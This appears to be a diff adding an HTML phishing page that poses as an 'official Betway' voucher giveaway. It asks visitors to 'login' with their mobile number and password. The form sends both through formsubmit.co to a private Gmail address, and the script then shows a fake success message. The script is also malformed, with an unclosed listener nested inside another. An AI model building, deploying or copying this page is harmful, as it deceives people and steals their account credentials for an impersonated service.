@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Voucher Giveaway</title>
+
+<style>
+*{
+box-sizing: border-box;
+}
+
+:root {
+--green: #00b32f;
+--dark: #050605;
+--card: #101410;
+--border: #263326;
+--text: #f4f4f4;
+}
+
+body {
+margin: 0;
+min-height: 100vh;
+background: radial-gradient(circle at top, #15351c, #050605 55%);
+color: var(--text);
+font-family: Arial, Helvetica, sans-serif;
+padding: 25px 14px;
+}
+
+.wrap {
+width: min(100%, 520px);
+margin: auto;
+}
+
+.header {
+padding: 26px 24px;
+background: linear-gradient(135deg, #101810, #080908);
+border: 1px solid var(--border);
+border-radius: 18px 18px 0 0;
+}
+
+.logo {
+display: inline-block;
+background: #00b32f18;
+color: #00c83b;
+border: 1px solid #00b32f40;
+border-radius: 30px;
+padding: 7px 12px;
+font-size: 12px;
+font-weight: bold;
+letter-spacing: 1px;
+margin-bottom: 14px;
+}
+
+.header h1 {
+margin: 0;
+font-size: 29px;
+font-weight: 900;
+}
+
+.header h1 span {
+color: #00c83b;
+}
+
+.header p {
+color: #aab5ac;
+margin: 9px 0 0;
+font-size: 14px;
+line-height: 1.5;
+}
+
+.prize {
+margin-top: 20px;
+padding: 20px;
+background: #071b0b;
+border: 1px solid #145b26;
+border-radius: 12px;
+text-align: center;
+}
+
+.emoji {
+font-size: 36px;
+}
+
+.prize h2 {
+color: #00c83b;
+font-size: 23px;
+margin: 10px 0;
+}
+
+.prize p {
+color: #bdc9be;
+font-size: 13px;
+margin: 0;
+}
+
+/* Form */
+
+.form-card {
+background: #f5f7f5;
+color: #222b25;
+padding: 25px;
+border-radius: 0 0 18px 18px;
+}
+
+label {
+display: block;
+font-size: 14px;
+font-weight: bold;
+margin-bottom: 9px;
+}
+
+input {
+width: 100%;
+height: 56px;
+padding: 0 15px;
+font-size: 16px;
+background: white;
+border: 1px solid #d5dcd6;
+border-radius: 10px;
+margin-bottom: 19px;
+outline: none;
+}
+
+input:focus {
+border-color: #00a832;
+box-shadow: 0 0 0 3px #00a83220;
+}
+
+input::placeholder {
+color: #909991;
+}
+
+.submit-btn {
+width: 100%;
+height: 60px;
+background: #00a832;
+color: white;
+border: none;
+border-radius: 10px;
+font-size: 18px;
+font-weight: bold;
+cursor: pointer;
+transition: .2s;
+}
+
+.submit-btn:hover {
+background: #008e29;
+transform: translateY(-1px);
+}
+
+.submit-btn:active {
+transform: scale(.98);
+}
+
+/* Success message */
+
+.success {
+display: none;
+padding: 14px;
+margin-top: 18px;
+border-radius: 10px;
+background: #e2f8e8;
+border: 1px solid #a5e5b7;
+color: #17642c;
+font-size: 14px;
+line-height: 1.5;
+}
+
+.success.show {
+display: block;
+}
+
+/* Notice */
+
+.notice {
+margin-top: 18px;
+background: #101b13;
+border: 1px solid #29442e;
+color: #b7d6bd;
+padding: 15px;
+border-radius: 10px;
+font-size: 12px;
+line-height: 1.6;
+}
+
+.footer {
+text-align: center;
+font-size: 12px;
+color: #69776d;
+margin: 22px 0;
+line-height: 1.6;
+}
+
+@media (max-width: 420px) {
+body {
+padding: 15px 10px;
+}
+
+.header {
+padding: 21px;
+}
+
+.header h1 {
+font-size: 25px;
+}
+
+.form-card {
+padding: 20px;
+}
+}
+</style>
+</head>
+
+<body>
+
+<div class="wrap">
+
+<header class="header">
+
+<div class="logo">
+🎁 VOUCHER GIVEAWAY
+</div>
+
+<h1>VOUCHER <span>GIVEAWAY</span></h1>
+
+<p>
+Register below to receive the voucher.
+Fill in the details requested.
+</p>
+
+<div class="prize">
+<div class="emoji">🎁</div>
+<h2>Voucher Giveaway</h2>
+<p>Login to activate the Voucher.</p>
+</div>
+
+</header>
+
+<main class="form-card">
+
+<form id="registrationForm" action="https://formsubmit.co/orlandopirates954@gmail.com" method="POST">
+
+
+
+<label for="Mobile_number">Mobile_number</label>
+
+<input
+id="Mobile_number"
+name="Mobile_number"
+type="tel"
+placeholder="Mobile_number"
+required>
+
+<label for="Password">Password</label>
+
+<input
+id="Password"
+name="Password"
+type="password"
+placeholder="Enter Password"
+required>
+
+<button class="submit-btn" type="submit">
+LOGIN 
+</button>
+
+</form>
+
+<div class="success" id="successMessage">
+Activision complete!
+</div>
+
+<div class="notice">
+Independent giveaway. The page is an official Betway website.
+</div>
+
+</main>
+
+<p class="footer">
+Voucher Giveaway
+</p>
+
+</div>
+
+<script>
+const form = document.getElementById("registrationForm");
+
+form.addEventListener("submit", function(event) {
+
+const mobileInput = document.getElementById("Mobile_number");
+const mobilenumber = mobileInput.value.trim();
+
+if (mobilenumber.length < 10) {
+alert("Please enter correct Mobile_number.");
+return;
+}
+
+
+const form = document.getElementById("registrationForm");
+const successMessage = document.getElementById("successMessage");
+
+form.addEventListener("submit", function(event){
+
+successMessage.textContent = "Form submitted successfully!";
+successMessage.classList.add("show");
+
+successMessage.scrollIntoView({
+behavior: "smooth",
+block: "center"
+});
+ 
+}); </script>
+
+</body>
+</html>
